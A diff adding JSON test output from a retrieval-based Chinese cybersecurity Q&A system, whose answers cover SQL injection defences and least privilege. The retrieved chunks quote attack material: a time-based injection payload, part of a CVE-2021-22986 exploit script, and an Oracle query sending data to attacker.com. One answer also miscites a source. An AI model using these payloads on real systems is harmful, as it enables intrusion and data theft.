@@ -1,0 +1,148 @@
+{
+  "status": {
+    "index_ready": true,
+    "model_ready": true,
+    "model": "Qwen/Qwen3.5-9B",
+    "index": {
+      "documents": 17405,
+      "chunks": 51870,
+      "dimensions": 512,
+      "method": "bge dense cosine",
+      "model": "BAAI/bge-small-zh-v1.5",
+      "pooling": "CLS, L2 normalized",
+      "chunk_tokens": 384,
+      "overlap_tokens": 64,
+      "title_tokens_max": 96,
+      "corpus_split": "train",
+      "build_seconds": 41.09
+    }
+  },
+  "followup": {
+    "answer": "即使使用了预编译语句，仍需数据库最小权限作为纵深防御，原因如下：\n\n1. **弥补实现缺陷或配置错误**\n   若开发过程中误用字符串拼接而非参数化查询（如 [2] 中对比的 `String sql = ... + userId`），攻击者可直接执行恶意 SQL；此时若账户拥有 `DROP TABLE` 等高危权限，将导致灾难性后果 [2]。\n\n2. **限制横向移动与数据破坏范围**\n   当预编译机制失效或存在其他绕过手段时，最小权限原则能确保攻击者即便成功注入，也仅能访问特定表或字段，而无法删除整个数据库或修改系统结构 [3]。\n\n3. **阻断带外攻击与敏感操作**\n   针对 Oracle 等数据库特有的漏洞利用（如 [3] 提到的 `utl_http.request` 或文件读取），若数据库账户无网络访问或文件系统写入权限，可从根本上切断此类攻击路径 [3]。",
+    "sources": [
+      {
+        "id": "ebbe4d1facb839fb258d-0",
+        "doc_id": "ebbe4d1facb839fb258d",
+        "title": "预编译语句(Prepared Statement)为什么能防止SQL注入?",
+        "text": "预编译语句将SQL结构与数据分离:数据库引擎先编译SQL模板(如 SELECT * FROM users WHERE id=?),确定语义结构,此时占位符?处不含任何数据;后续执行阶段传入的用户数据仅被视为纯数据值,不再参与SQL语法解析。无论用户输入包含何种SQL控制字符(单引号、注释符等),均不会改变已编译的SQL结构。Java JDBC示例:PreparedStatement ps = conn.prepareStatement(\"SELECT * FROM users WHERE id=?\"); ps.setInt(1, userId); 对比拼接方式:String sql = \"SELECT * FROM users WHERE id=\" + userId; 前者安全,后者存在注入风险。",
+        "source_url": "https://huggingface.co/datasets/uninhibited-scholar/cybersec-qa-dataset-zh",
+        "source_line": 4,
+        "start": 0,
+        "end": 353,
+        "score": 0.788196,
+        "citation": 1
+      },
+      {
+        "id": "14917987e6500141941a-1004",
+        "doc_id": "14917987e6500141941a",
+        "title": "请详细解释基于时间的盲注SQL注入(Time-based blind SQL injection)的原理、攻击方法以及防御措施,并提供一个实际的CVE案例(如CVE-2021-22986)的成因、受影响版本、POC和修复方案。",
+        "text": ",\"path\":\"'; SELECT SLEEP(5);--\"}]}]\n  }\n  ```\n  若响应延迟5秒,则漏洞存在。\n- **修复**:升级至F5 BIG-IP 16.1.1、15.1.4、14.1.5、13.1.5、12.1.7或更高版本。\n\n### 防御措施\n1. **参数化查询**:使用预编译语句(如Java PreparedStatement、Python parameterized queries)彻底分离数据和代码。\n2. **输入验证**:白名单过滤,禁止特殊字符(如单引号、分号)。\n3. **最小权限**:数据库账户仅授予必要权限,禁用危险函数(如`SLEEP`)。\n4. **WAF规则**:检测时间延迟模式(如`SLEEP\\(\\d+\\)`)。\n\n### 代码示例(Python利用脚本)\n```python\nimport requests\nimport time\n\ndef time_based_blind(url, payload):\n    start = time.time()\n    r = requests.post(url, json=payload, verify=False)\n    elapsed = time.time() - start\n    return elapsed > 4.5  # 阈值判断\n\n# 枚举数据库版本\npayload = {\n    \"name\": \"test\",\n    \"strategy\": \"/Common/first-match\",\n    \"rules\": [{\"name\":",
+        "source_url": "https://huggingface.co/datasets/uninhibited-scholar/cybersec-qa-dataset-zh",
+        "source_line": 5472,
+        "start": 1004,
+        "end": 1690,
+        "score": 0.727508,
+        "citation": 2
+      },
+      {
+        "id": "e9fb0ce494825c5a79f4-0",
+        "doc_id": "e9fb0ce494825c5a79f4",
+        "title": "SQL注入在Oracle数据库中的特有利用技术有哪些?",
+        "text": "Oracle SQL注入特有技术:1. 注释语法:Oracle不支持`--`注释(需`--`+换行),但支持`/*...*/`;实际中通常用空白代替注释,或用`AND 1=1`平衡条件;2. 字符串连接:Oracle用`||`而非`+`连接字符串:`'a'||'b'='ab'`;3. 报错注入:`ctxsys.drithsx.sn(1,(SELECT banner FROM v$version WHERE rownum=1))`触发ORA错误带出数据;`dbms_xmlgen.getxml('SELECT username FROM all_users')`在XML中返回数据;4. 枚举元数据:数据库版本`SELECT * FROM v$version`;所有表`SELECT table_name FROM all_tables`;所有列`SELECT column_name FROM all_tab_columns WHERE table_name='USERS'`;当前用户`SELECT user FROM dual`;5. 时间盲注:`SELECT CASE WHEN (1=1) THEN dbms_pipe.receive_message('a',5) ELSE 1 END FROM dual`(延迟5秒);6. 带外数据提取:`SELECT utl_http.request('http://attacker.com/?d='||user) FROM dual`(需网络权限);UTL_FILE读文件;7. Java存储",
+        "source_url": "https://huggingface.co/datasets/uninhibited-scholar/cybersec-qa-dataset-zh",
+        "source_line": 659,
+        "start": 0,
+        "end": 674,
+        "score": 0.711177,
+        "citation": 3
+      },
+      {
+        "id": "98e06f4503014bb4ea93-1106",
+        "doc_id": "98e06f4503014bb4ea93",
+        "title": "在对基于Spring Framework的Java Web应用进行源代码审计时,如何有效识别并绕过SpEL(Spring Expression Language)注入防御机制(如SimpleEvaluationContext),挖掘深层RCE漏洞?",
+        "text": "输入作为参数传入预编译的表达式上下文中。\n\n严格隔离用户输入与表达式解析逻辑,并采用最小权限的只读上下文,是彻底消除SpEL注入风险的根本手段。",
+        "source_url": "https://huggingface.co/datasets/uninhibited-scholar/cybersec-qa-dataset-zh",
+        "source_line": 21657,
+        "start": 1106,
+        "end": 1178,
+        "score": 0.710078,
+        "citation": 4
+      }
+    ],
+    "refused": false,
+    "mode": "llm",
+    "input_tokens": 1230,
+    "max_output_tokens": 1200,
+    "latency_ms": 8047
+  },
+  "out_of_domain": {
+    "answer": "当前知识库没有足够的相关证据，暂时无法可靠回答。请补充具体技术、产品或场景。",
+    "sources": [],
+    "refused": true,
+    "mode": "evidence_gate",
+    "latency_ms": 78
+  },
+  "history_budget_test": {
+    "synthetic_repetition_of_real_answer": true,
+    "history_tokens_before_trimming": 11347,
+    "result": {
+      "answer": "预编译语句通过将 SQL 结构与用户数据分离，确保数据库先解析模板结构再处理纯数值参数，从而阻止用户输入中的控制字符改变查询逻辑 [2]。",
+      "sources": [
+        {
+          "id": "98e06f4503014bb4ea93-1106",
+          "doc_id": "98e06f4503014bb4ea93",
+          "title": "在对基于Spring Framework的Java Web应用进行源代码审计时,如何有效识别并绕过SpEL(Spring Expression Language)注入防御机制(如SimpleEvaluationContext),挖掘深层RCE漏洞?",
+          "text": "输入作为参数传入预编译的表达式上下文中。\n\n严格隔离用户输入与表达式解析逻辑,并采用最小权限的只读上下文,是彻底消除SpEL注入风险的根本手段。",
+          "source_url": "https://huggingface.co/datasets/uninhibited-scholar/cybersec-qa-dataset-zh",
+          "source_line": 21657,
+          "start": 1106,
+          "end": 1178,
+          "score": 0.655003,
+          "citation": 1
+        },
+        {
+          "id": "ebbe4d1facb839fb258d-0",
+          "doc_id": "ebbe4d1facb839fb258d",
+          "title": "预编译语句(Prepared Statement)为什么能防止SQL注入?",
+          "text": "预编译语句将SQL结构与数据分离:数据库引擎先编译SQL模板(如 SELECT * FROM users WHERE id=?),确定语义结构,此时占位符?处不含任何数据;后续执行阶段传入的用户数据仅被视为纯数据值,不再参与SQL语法解析。无论用户输入包含何种SQL控制字符(单引号、注释符等),均不会改变已编译的SQL结构。Java JDBC示例:PreparedStatement ps = conn.prepareStatement(\"SELECT * FROM users WHERE id=?\"); ps.setInt(1, userId); 对比拼接方式:String sql = \"SELECT * FROM users WHERE id=\" + userId; 前者安全,后者存在注入风险。",
+          "source_url": "https://huggingface.co/datasets/uninhibited-scholar/cybersec-qa-dataset-zh",
+          "source_line": 4,
+          "start": 0,
+          "end": 353,
+          "score": 0.65417,
+          "citation": 2
+        },
+        {
+          "id": "14917987e6500141941a-1004",
+          "doc_id": "14917987e6500141941a",
+          "title": "请详细解释基于时间的盲注SQL注入(Time-based blind SQL injection)的原理、攻击方法以及防御措施,并提供一个实际的CVE案例(如CVE-2021-22986)的成因、受影响版本、POC和修复方案。",
+          "text": ",\"path\":\"'; SELECT SLEEP(5);--\"}]}]\n  }\n  ```\n  若响应延迟5秒,则漏洞存在。\n- **修复**:升级至F5 BIG-IP 16.1.1、15.1.4、14.1.5、13.1.5、12.1.7或更高版本。\n\n### 防御措施\n1. **参数化查询**:使用预编译语句(如Java PreparedStatement、Python parameterized queries)彻底分离数据和代码。\n2. **输入验证**:白名单过滤,禁止特殊字符(如单引号、分号)。\n3. **最小权限**:数据库账户仅授予必要权限,禁用危险函数(如`SLEEP`)。\n4. **WAF规则**:检测时间延迟模式(如`SLEEP\\(\\d+\\)`)。\n\n### 代码示例(Python利用脚本)\n```python\nimport requests\nimport time\n\ndef time_based_blind(url, payload):\n    start = time.time()\n    r = requests.post(url, json=payload, verify=False)\n    elapsed = time.time() - start\n    return elapsed > 4.5  # 阈值判断\n\n# 枚举数据库版本\npayload = {\n    \"name\": \"test\",\n    \"strategy\": \"/Common/first-match\",\n    \"rules\": [{\"name\":",
+          "source_url": "https://huggingface.co/datasets/uninhibited-scholar/cybersec-qa-dataset-zh",
+          "source_line": 5472,
+          "start": 1004,
+          "end": 1690,
+          "score": 0.63406,
+          "citation": 3
+        },
+        {
+          "id": "1b4e486c42e380247606-2120",
+          "doc_id": "1b4e486c42e380247606",
+          "title": "Laravel 5.8.30之前版本中order by子句的SQL注入漏洞(CVE-2019-10742)是如何工作的?请提供详细的技术分析、POC和防御措施。",
+          "text": "$column)) {\n            throw new InvalidArgumentException('Invalid column name.');\n        }\n    }\n    // ... 后续处理\n}\n```\n通过正则表达式限制,阻止了函数调用和括号等特殊字符的注入。",
+          "source_url": "https://huggingface.co/datasets/uninhibited-scholar/cybersec-qa-dataset-zh",
+          "source_line": 5569,
+          "start": 2120,
+          "end": 2271,
+          "score": 0.630807,
+          "citation": 4
+        }
+      ],
+      "refused": false,
+      "mode": "llm",
+      "input_tokens": 6502,
+      "max_output_tokens": 1200,
+      "latency_ms": 2911
+    }
+  },
+  "scope": "Functional integration checks; not accuracy, hallucination-rate or long-context benchmark"
+}
